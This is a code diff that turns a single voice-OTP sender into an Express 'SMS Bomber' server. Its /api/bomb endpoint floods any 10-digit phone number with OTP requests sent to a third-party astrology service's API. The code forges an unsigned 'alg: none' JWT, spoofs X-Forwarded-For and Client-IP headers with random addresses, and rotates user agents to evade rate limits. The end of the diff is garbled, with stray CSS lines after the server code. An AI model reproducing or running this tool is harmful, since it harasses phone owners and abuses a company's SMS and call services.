@@ -1,109 +1,223 @@
-// Helper functions
-function base64urlEncode(str) {
-    return btoa(str)
-        .replace(/\+/g, '-')
-        .replace(/\//g, '_')
-        .replace(/=+$/, '');
-}
+const express = require('express');
+const axios = require('axios');
+const crypto = require('crypto');
+const path = require('path');
 
-function generateToken() {
-    const header = { alg: "none", typ: "JWT" };
-    const payload = {
-        UserType: "TtaAppUser",
-        EntityId: "29426901",
-        SourceUserType: "TtaAppUser",
-        SourceEntityId: "29426901",
-        nbf: Math.floor(Date.now() / 1000),
-        exp: Math.floor(Date.now() / 1000) + 7776000
-    };
-    const encodedHeader = base64urlEncode(JSON.stringify(header));
-    const encodedPayload = base64urlEncode(JSON.stringify(payload));
-    return `${encodedHeader}.${encodedPayload}.`;
-}
+const app = express();
+const PORT = process.env.PORT || 3000;
 
-function randomDeviceId() {
-    const buf = new Uint8Array(8);
-    crypto.getRandomValues(buf);
-    return Array.from(buf).map(b => b.toString(16).padStart(2, '0')).join('');
-}
+// Middleware
+app.use(express.json());
+app.use(express.urlencoded({ extended: true }));
+app.use(express.static('public'));
 
-function randomIP() {
+// API Configuration
+const APIS = [
+    {
+        "name": "Astroyogi Send OTP",
+        "url": "https://comm.astroyogi.com/api/OtpComm/SendOtp",
+        "method": "POST",
+        "headers": {
+            "Host": "comm.astroyogi.com",
+            "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Mobile Safari/537.36",
+            "Accept": "application/json, text/plain, */*",
+            "Accept-Encoding": "gzip, deflate, br, zstd",
+            "Content-Type": "application/json",
+            "sec-ch-ua-platform": "\"Android\"",
+            "authorization": "Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJVc2VyVHlwZSI6IldlYlVzZXIiLCJFbnRpdHlJZCI6IjAiLCJTb3VyY2VVc2VyVHlwZSI6IiIsIlNvdXJjZUVudGl0eUlkIjoiIiwibmJmIjoxNzg0ODI1MzUzLCJleHAiOjE3OTI2MDEzNTN9.",
+            "accept-language": "en-US",
+            "sec-ch-ua": "\"Not;A=Brand\";v=\"8\", \"Chromium\";v=\"150\", \"Google Chrome\";v=\"150\"",
+            "sec-ch-ua-mobile": "?1",
+            "origin": "https://www.astroyogi.com",
+            "sec-fetch-site": "same-site",
+            "sec-fetch-mode": "cors",
+            "sec-fetch-dest": "empty",
+            "referer": "https://www.astroyogi.com/registration/login.aspx",
+            "priority": "u=1, i"
+        },
+        "body": {
+            "phoneCode": "91",
+            "countryCode": "IN",
+            "mobileNumber": "{no}",
+            "platform": "Web",
+            "IpAddress": "171.79.39.30",
+            "requestType": "call",
+            "countryCodeByHeader": "IN"
+        }
+    }
+];
+
+// Generate random IP
+function generateRandomIP() {
     return Math.floor(Math.random() * 255) + 1 + '.' +
-           Math.floor(Math.random() * 255) + '.' +
-           Math.floor(Math.random() * 255) + '.' +
-           (Math.floor(Math.random() * 254) + 1);
+        Math.floor(Math.random() * 255) + '.' +
+        Math.floor(Math.random() * 255) + '.' +
+        (Math.floor(Math.random() * 254) + 1);
 }
 
-async function sendOTP(mobile) {
-    const cleanPhone = mobile.replace(/\D/g, '');
-    if (cleanPhone.length !== 10) {
-        throw new Error('Mobile number must be exactly 10 digits');
+// Generate random User-Agent
+function generateRandomUserAgent() {
+    const agents = [
+        'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36',
+        'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36',
+        'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36',
+        'Mozilla/5.0 (iPhone; CPU iPhone OS 16_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.0 Mobile/15E148 Safari/604.1',
+        'Mozilla/5.0 (Linux; Android 13; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Mobile Safari/537.36'
+    ];
+    return agents[Math.floor(Math.random() * agents.length)];
+}
+
+// Make single API request
+async function makeRequest(api, mobile) {
+    const url = api.url.replace(/{no}/g, mobile).replace(/{cc}/g, '91').replace(/{dur}/g, '1');
+    
+    const headers = { ...api.headers };
+    headers['X-Forwarded-For'] = generateRandomIP();
+    headers['Client-IP'] = generateRandomIP();
+    headers['User-Agent'] = generateRandomUserAgent();
+    headers['Accept-Language'] = 'en-US,en;q=0.9';
+    headers['Cache-Control'] = 'no-cache';
+    headers['Pragma'] = 'no-cache';
+    headers['Connection'] = 'close';
+
+    let data = null;
+    if (api.body && api.method !== 'GET') {
+        data = JSON.stringify(api.body);
+        data = data.replace(/{no}/g, mobile).replace(/{cc}/g, '91');
     }
 
-    const response = await fetch('https://comm.astroyogi.com/api/OtpComm/SendOtp', {
-        method: 'POST',
-        headers: {
-            'Content-Type': 'application/json',
-            'authorization': 'Bearer ' + generateToken(),
-            'User-Agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36',
-            'X-Forwarded-For': randomIP(),
-            'Client-IP': randomIP()
-        },
-        body: JSON.stringify({
-            phoneCode: '91',
-            countryCode: 'IN',
-            mobileNumber: cleanPhone,
-            platform: 'Web',
-            requestType: 'call',
-            phoneDeviceId: randomDeviceId()
-        })
-    });
+    const startTime = Date.now();
 
-    const data = await response.json();
-    return {
-        success: response.status === 200,
-        status: response.status,
-        data: data
-    };
+    try {
+        const response = await axios({
+            method: api.method,
+            url: url,
+            headers: headers,
+            data: data,
+            timeout: 3000,
+            maxRedirects: 2,
+            validateStatus: () => true // Don't throw on any status
+        });
+
+        const timeTaken = Date.now() - startTime;
+
+        let responseData = null;
+        try {
+            responseData = typeof response.data === 'string' ? JSON.parse(response.data) : response.data;
+        } catch (e) {
+            responseData = response.data;
+        }
+
+        return {
+            name: api.name,
+            httpCode: response.status,
+            time: timeTaken,
+            success: response.status >= 200 && response.status < 300,
+            response: responseData
+        };
+    } catch (error) {
+        return {
+            name: api.name,
+            httpCode: 0,
+            time: 0,
+            success: false,
+            response: { error: error.message }
+        };
+    }
 }
 
-function getHTML() {
-    return `<!DOCTYPE html>
-<html>
-<head>
-    <title>Voice OTP Sender</title>
-    <style>
-        * { margin:0; padding:0; box-sizing:border-box; }
-        body {
-            font-family: Arial, sans-serif;
-            max-width: 500px;
-            margin: 50px auto;
-            padding: 20px;
-            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
-            min-height: 100vh;
+// Make concurrent requests with batching
+async function makeConcurrentRequests(apis, mobile, batchSize = 80) {
+    const results = [];
+    const shuffledApis = [...apis].sort(() => Math.random() - 0.5);
+    const batches = [];
+
+    for (let i = 0; i < shuffledApis.length; i += batchSize) {
+        batches.push(shuffledApis.slice(i, i + batchSize));
+    }
+
+    for (let batchIndex = 0; batchIndex < batches.length; batchIndex++) {
+        const batch = batches[batchIndex];
+        const batchPromises = batch.map(api => makeRequest(api, mobile));
+        const batchResults = await Promise.allSettled(batchPromises);
+
+        batchResults.forEach((result, index) => {
+            if (result.status === 'fulfilled') {
+                results.push(result.value);
+            } else {
+                results.push({
+                    name: batch[index].name,
+                    httpCode: 0,
+                    time: 0,
+                    success: false,
+                    response: { error: 'Request failed' }
+                });
+            }
+        });
+
+        // Small delay between batches to prevent rate limiting
+        if (batchIndex < batches.length - 1) {
+            await new Promise(resolve => setTimeout(resolve, 100));
         }
-        .container {
-            background: white;
-            padding: 30px;
-            border-radius: 10px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
-        }
-        h1 { color: #333; text-align: center; margin-bottom: 20px; }
-        input {
-            width: 100%;
-            padding: 12px;
-            margin: 10px 0;
-            border: 2px solid #ddd;
-            border-radius: 5px;
-            font-size: 16px;
-        }
-        input:focus {
-            outline: none;
-            border-color: #764ba2;
-        }
-        button {
-            width: 100%;
-            padding: 12px;
+    }
+
+    return results;
+}
+
+// API Routes
+app.get('/', (req, res) => {
+    res.sendFile(path.join(__dirname, 'public', 'index.html'));
+});
+
+app.get('/api/bomb', async (req, res) => {
+    const mobile = req.query.mobile ? req.query.mobile.replace(/[^0-9]/g, '') : '';
+
+    // Validate
+    if (!mobile || mobile.length !== 10) {
+        return res.status(400).json({
+            success: false,
+            message: 'Please enter a valid 10-digit number'
+        });
+    }
+
+    try {
+        const startTime = Date.now();
+        const results = await makeConcurrentRequests(APIS, mobile, 100);
+        const totalTime = ((Date.now() - startTime) / 1000).toFixed(2);
+
+        const successful = results.filter(r => r.success).length;
+        const failed = results.length - successful;
+
+        res.json({
+            success: true,
+            message: `SMS Bombing completed on ${mobile}`,
+            time: totalTime,
+            stats: {
+                total: results.length,
+                successful: successful,
+                failed: failed,
+                rate: results.length > 0 ? Math.round((successful / results.length) * 100) : 0
+            },
+            results: results
+        });
+    } catch (error) {
+        res.status(500).json({
+            success: false,
+            message: 'Error: ' + error.message
+        });
+    }
+});
+
+// Health check
+app.get('/health', (req, res) => {
+    res.json({ status: 'OK', timestamp: new Date().toISOString() });
+});
+
+// Start server
+app.listen(PORT, () => {
+    console.log(`🚀 SMS Bomber Server running on http://localhost:${PORT}`);
+    console.log(`📱 Send GET request to /api/bomb?mobile=9876543210`);
+});            padding: 12px;
             background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
             color: white;
             border: none;
